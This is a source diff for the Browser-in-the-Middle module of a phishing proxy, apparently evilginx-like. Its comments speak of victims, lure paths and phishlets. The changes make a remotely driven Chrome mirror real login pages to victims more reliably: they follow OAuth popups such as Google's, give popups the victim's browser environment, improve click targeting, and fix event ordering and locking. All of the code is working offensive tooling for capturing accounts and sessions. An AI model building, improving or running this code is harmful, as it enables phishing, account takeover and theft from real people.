@@ -111,6 +111,9 @@ func NewBitmManager(p *HttpProxy) *BitmManager {
 		preview:  make(map[string]bitmPreview),
 		max:      bitmMaxSessions,
 	}
+	if p.cfg != nil {
+		m.max = p.cfg.GetBitmMaxSessions()
+	}
 	// browsers left behind by an unclean shutdown keep ~200MB each
 	if out, err := exec.Command("pkill", "-f", "bitm-chrome-").Output(); err == nil && len(out) == 0 {
 	}
@@ -122,6 +125,13 @@ func NewBitmManager(p *HttpProxy) *BitmManager {
 // browser. Everything on a bitm host goes to the shell; the victim's address
 // bar keeps the lure path while the real page is rendered in a canvas.
 func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
+	// The transport host (bitm.<domain>) is shared by every BitM phishlet on
+	// that domain, so it cannot identify the phishlet on its own. The shell
+	// sends its own host as ?h=; resolve that first so two BitM phishlets on
+	// one domain (Msoft and Mchina) never pick each other's profile.
+	if h := strings.TrimSpace(r.URL.Query().Get("h")); h != "" {
+		pl = m.p.bitmRequestPhishlet(pl, h)
+	}
 	if r.URL.Path == bitmWSPath {
 		m.serveWS(w, r, pl)
 		return
@@ -472,6 +482,7 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 		envIn:      make(chan struct{}),
 		autoFired:  make(map[string]bool),
 		targetSess: make(map[string]string),
+		targetQ:    make(chan func(), 256),
 	}
 	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
@@ -601,6 +612,11 @@ type BitmSession struct {
 	sessPrev   string
 	targetSess map[string]string
 	tgtMu      sync.Mutex
+	popMu      sync.Mutex // serialises popup attach/close transitions
+	// target events are handled in arrival order by one worker: attaching a
+	// target needs a CDP reply on the same socket readCDP is reading, so the
+	// handler must not run inside readCDP itself
+	targetQ chan func()
 	vw, vh     int
 	wmu        sync.Mutex
 	cmdID      int64
@@ -609,6 +625,7 @@ type BitmSession struct {
 	envIn      chan struct{}
 	envMu      sync.Mutex
 	pendEnv    *bitmMsg
+	lastEnv    *bitmMsg
 	vdpr       float64
 	vmobile    bool
 	httpMode   bool
@@ -642,8 +659,27 @@ type BitmSession struct {
 func (b *BitmSession) start() {
 	b.startOn.Do(func() {
 		close(b.started)
+		go b.targetWorker()
 		go b.run()
 	})
+}
+
+func (b *BitmSession) targetWorker() {
+	for {
+		select {
+		case fn := <-b.targetQ:
+			fn()
+		case <-b.done:
+			return
+		}
+	}
+}
+
+func (b *BitmSession) enqueueTarget(fn func()) {
+	select {
+	case b.targetQ <- fn:
+	case <-b.done:
+	}
 }
 
 func (b *BitmSession) stats() (int, time.Time, time.Time) {
@@ -1178,6 +1214,10 @@ func (b *BitmSession) applyPendingEnv() {
 }
 
 func (b *BitmSession) applyEnvNow(m *bitmMsg) {
+	cp := *m
+	b.envMu.Lock()
+	b.lastEnv = &cp
+	b.envMu.Unlock()
 	if m.DPR <= 0 {
 		m.DPR = 1
 	}
@@ -1280,12 +1320,20 @@ func (b *BitmSession) clickRef(m *bitmMsg) {
 	q := `(function(){var id=` + strconv.Quote(m.ID) + `,js=` + strconv.Quote(m.Js) + `,tx=` + strconv.Quote(m.Tx) + `;` +
 		`var want=(tx||"").replace(/\s+/g," ").trim().toLowerCase();` +
 		`var l=document.querySelectorAll("a,button,[role=button],div[jsname],input[type=submit],input[type=button]");` +
+		`var best=null,bs=1e15;` +
 		`for(var i=0;i<l.length;i++){var e=l[i],r=e.getBoundingClientRect();if(!r.width||!r.height)continue;` +
-		`if(id){if(e.id!==id)continue}else if(js){if(e.getAttribute("jsname")!==js)continue}` +
-		`else if(want){var lab=(e.innerText||e.value||"").replace(/\s+/g," ").trim().toLowerCase();` +
-		`if(lab!==want&&lab.indexOf(want)<0)continue}` +
-		`e.setAttribute("data-bm-hit","1");` +
-		`return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2,tag:e.tagName,href:e.href||""})}return""})()`
+		`var lab=(e.innerText||e.value||"").replace(/\s+/g," ").trim().toLowerCase();` +
+		`var ex=lab===want?1:(lab.indexOf(want)>=0?2:3);if(!want)ex=4;` +
+		`var ok=false,sc=9;` +
+		`if(id){if(e.id===id){ok=true;sc=1}}` +
+		`else if(js){if(e.getAttribute("jsname")===js){ok=true;sc=(want&&ex<=2)?ex:5}}` +
+		`else if(want){if(ex<=2){ok=true;sc=ex}}` +
+		`if(!ok)continue;` +
+		// smallest element wins ties: a button beats a wrapper div with the same label
+		`var score=sc*1e12+r.width*r.height;if(score<bs){bs=score;best=e}}` +
+		`if(!best)return"";` +
+		`best.setAttribute("data-bm-hit","1");var r=best.getBoundingClientRect();` +
+		`return JSON.stringify({x:r.left+r.width/2,y:r.top+r.height/2,tag:best.tagName,href:best.href||""})})()`
 	raw := b.evalJSON(q)
 	var p struct {
 		X   float64 `json:"x"`
@@ -1307,16 +1355,21 @@ func (b *BitmSession) clickRef(m *bitmMsg) {
 	// window.open needs transient activation, which Chrome only grants to the
 	// focused frame
 	b.call("Page.bringToFront", nil)
+	// Watch for a trusted click so the gesture fallback below does not click a
+	// second time (which would open two OAuth popups for one button press).
+	b.evalJSON(`(function(){window.__bmHit=0;var h=function(e){if(e.isTrusted){window.__bmHit=1;document.removeEventListener("click",h,true)}};document.addEventListener("click",h,true);return"1"})()`)
 	b.clickAt(p.X, p.Y)
 	log.Debug("bitm: el clicked %.0f,%.0f", p.X, p.Y)
-	// window.open needs transient activation; probe it so a silently blocked
-	// popup is visible in the log instead of looking like a dead button
-	if v := b.evalJSON(`(function(){try{var w=window.open("about:blank","bmprobe");if(!w)return"blocked";return"ok"}catch(e){return"err"}})()`); v != "" && v != "ok" {
-		log.Debug("bitm: window.open %s", v)
+	// CDP mouse events do not always leave activation behind, so if the trusted
+	// click did not reach the page, run the element's own click with an explicit
+	// user gesture. If the page navigated, there is no window to ask, and the
+	// click already worked.
+	hit := b.evalJSON(`String(window.__bmHit||0)`)
+	if hit == "0" {
+		b.evalGesture(`(function(){var e=document.querySelector("[data-bm-hit]");if(!e)return"0";e.removeAttribute("data-bm-hit");e.click();return"1"})()`)
+	} else {
+		b.evalJSON(`(function(){var e=document.querySelector("[data-bm-hit]");if(e)e.removeAttribute("data-bm-hit");return"1"})()`)
 	}
-	// CDP mouse events do not always leave activation behind, so run the
-	// element's own click with an explicit user gesture, which does.
-	b.evalGesture(`(function(){var e=document.querySelector("[data-bm-hit]");if(!e)return"0";e.removeAttribute("data-bm-hit");e.click();return"1"})()`)
 	go b.burst()
 }
 
@@ -1802,11 +1855,11 @@ func (b *BitmSession) run() {
 	b.call("DOM.enable", nil)
 	b.call("CSS.enable", nil)
 	// provider popups (Google's OAuth window is the main one) arrive as new page
-	// targets; discovery lets the mirror follow them and come back
+	// targets; discovery lets the mirror follow them and come back. Do NOT turn
+	// on Target.setAutoAttach here: in headful Chrome it suspends window.open(),
+	// which leaves every popup as an empty about:blank window. We attach to a
+	// popup ourselves once its URL is known (switchPopup -> attachTo).
 	b.callBrowser("Target.setDiscoverTargets", map[string]any{"discover": true})
-	b.callBrowser("Target.setAutoAttach", map[string]any{
-		"autoAttach": true, "waitForDebuggerOnStart": false, "flatten": true,
-	})
 	// TMP b.call("Page.addScriptToEvaluateOnNewDocument", map[string]any{"source": bitmSpoofJS})
 	b.setViewport(bitmWidth, bitmHeight)
 	if b.hasEnv() {
@@ -2021,6 +2074,9 @@ func (b *BitmSession) attachTo(targetID string) bool {
 		return false
 	}
 	b.useSession(at.SessionID)
+	b.tgtMu.Lock()
+	b.targetSess[targetID] = at.SessionID
+	b.tgtMu.Unlock()
 	return true
 }
 
@@ -2037,6 +2093,14 @@ func (b *BitmSession) useSession(sess string) {
 		w, h = bitmWidth, bitmHeight
 	}
 	b.setViewport(w, h)
+	// a popup is a fresh target with its own emulation; give it the victim's
+	// environment too, not just the opener's
+	b.envMu.Lock()
+	le := b.lastEnv
+	b.envMu.Unlock()
+	if le != nil {
+		b.applyEnvNow(le)
+	}
 	b.call("Page.bringToFront", nil)
 }
 
@@ -2044,6 +2108,12 @@ func (b *BitmSession) useSession(sess string) {
 // popup) using the session auto-attach already created. The opener session is
 // remembered and restored when the popup goes away.
 func (b *BitmSession) adoptPopup(sess, targetID, pageURL, openerID string) {
+	b.popMu.Lock()
+	defer b.popMu.Unlock()
+	b.adoptPopupLocked(sess, targetID, pageURL, openerID)
+}
+
+func (b *BitmSession) adoptPopupLocked(sess, targetID, pageURL, openerID string) {
 	if targetID == "" || sess == "" || openerID == "" {
 		return
 	}
@@ -2063,12 +2133,19 @@ func (b *BitmSession) adoptPopup(sess, targetID, pageURL, openerID string) {
 
 // dropPopup returns the mirror to the opener when the popup session goes away.
 func (b *BitmSession) dropPopup(sess string) {
+	b.popMu.Lock()
+	defer b.popMu.Unlock()
 	b.tgtMu.Lock()
 	if sess == "" || sess != b.session() {
 		b.tgtMu.Unlock()
 		return
 	}
 	prevT, prevS := b.targetPrev, b.sessPrev
+	for id, s := range b.targetSess {
+		if s == sess {
+			delete(b.targetSess, id)
+		}
+	}
 	b.targetPrev, b.sessPrev, b.targetID = "", "", ""
 	b.tgtMu.Unlock()
 	if prevS == "" {
@@ -2093,6 +2170,8 @@ func (b *BitmSession) switchPopup(targetID, pageURL, openerID string) {
 	if targetID == "" || pageURL == "" || pageURL == "about:blank" || openerID == "" {
 		return
 	}
+	b.popMu.Lock()
+	defer b.popMu.Unlock()
 	b.tgtMu.Lock()
 	sess := b.targetSess[targetID]
 	cur := b.targetID
@@ -2101,15 +2180,16 @@ func (b *BitmSession) switchPopup(targetID, pageURL, openerID string) {
 		return
 	}
 	if sess != "" {
-		b.adoptPopup(sess, targetID, pageURL, openerID)
+		b.adoptPopupLocked(sess, targetID, pageURL, openerID)
 		return
 	}
 	log.Debug("bitm: popup %s has no session yet, attaching", targetID)
+	curS := b.session()
 	if !b.attachTo(targetID) {
 		return
 	}
 	b.tgtMu.Lock()
-	b.targetPrev, b.targetID = cur, targetID
+	b.targetPrev, b.sessPrev, b.targetID = cur, curS, targetID
 	b.tgtMu.Unlock()
 	log.Debug("bitm: popup(manual) %s -> %s", targetID, pageURL)
 	b.broadcast(map[string]any{"t": "popup", "on": true})
@@ -2118,7 +2198,10 @@ func (b *BitmSession) switchPopup(targetID, pageURL, openerID string) {
 
 // closePopup returns the mirror to the opener when a mirrored popup disappears.
 func (b *BitmSession) closePopup(targetID string) {
+	b.popMu.Lock()
+	defer b.popMu.Unlock()
 	b.tgtMu.Lock()
+	delete(b.targetSess, targetID)
 	if targetID != b.targetID {
 		b.tgtMu.Unlock()
 		return
@@ -2182,18 +2265,22 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 			}
 			// a popup is attached while still about:blank; remember the session
 			// and wait for a real URL before mirroring it
-			b.tgtMu.Lock()
-			b.targetSess[e.TargetInfo.TargetID] = e.SessionID
-			b.tgtMu.Unlock()
-			if e.TargetInfo.URL != "" && e.TargetInfo.URL != "about:blank" {
-				b.adoptPopup(e.SessionID, e.TargetInfo.TargetID, e.TargetInfo.URL, e.TargetInfo.OpenerID)
-			}
+			ev := e
+			b.enqueueTarget(func() {
+				b.tgtMu.Lock()
+				b.targetSess[ev.TargetInfo.TargetID] = ev.SessionID
+				b.tgtMu.Unlock()
+				if ev.TargetInfo.URL != "" && ev.TargetInfo.URL != "about:blank" {
+					b.adoptPopup(ev.SessionID, ev.TargetInfo.TargetID, ev.TargetInfo.URL, ev.TargetInfo.OpenerID)
+				}
+			})
 		case "Target.detachedFromTarget":
 			var e struct {
 				SessionID string `json:"sessionId"`
 			}
 			if json.Unmarshal(msg.Params, &e) == nil {
-				b.dropPopup(e.SessionID)
+				ev := e
+				b.enqueueTarget(func() { b.dropPopup(ev.SessionID) })
 			}
 		case "Target.targetInfoChanged":
 			log.Debug("bitm: targetInfoChanged %s", msg.Params)
@@ -2203,18 +2290,30 @@ func (b *BitmSession) readCDP(c *websocket.Conn) {
 					Type     string `json:"type"`
 					URL      string `json:"url"`
 					OpenerID string `json:"openerId"`
+					Attached bool   `json:"attached"`
 				} `json:"targetInfo"`
 			}
 			if json.Unmarshal(msg.Params, &e) != nil || e.TargetInfo.Type != "page" {
 				continue
 			}
-			b.switchPopup(e.TargetInfo.TargetID, e.TargetInfo.URL, e.TargetInfo.OpenerID)
+			// attachTo requests a CDP reply on this same socket; the target worker
+			// keeps the socket being read while preserving event order
+			ev := e
+			b.enqueueTarget(func() {
+				if !ev.TargetInfo.Attached {
+					// the target's session went away (popup closed / window torn down)
+					b.closePopup(ev.TargetInfo.TargetID)
+					return
+				}
+				b.switchPopup(ev.TargetInfo.TargetID, ev.TargetInfo.URL, ev.TargetInfo.OpenerID)
+			})
 		case "Target.targetDestroyed":
 			var e struct {
 				TargetID string `json:"targetId"`
 			}
 			if json.Unmarshal(msg.Params, &e) == nil {
-				b.closePopup(e.TargetID)
+				ev := e
+				b.enqueueTarget(func() { b.closePopup(ev.TargetID) })
 			}
 		case "Page.screencastFrame":
 			var f struct {
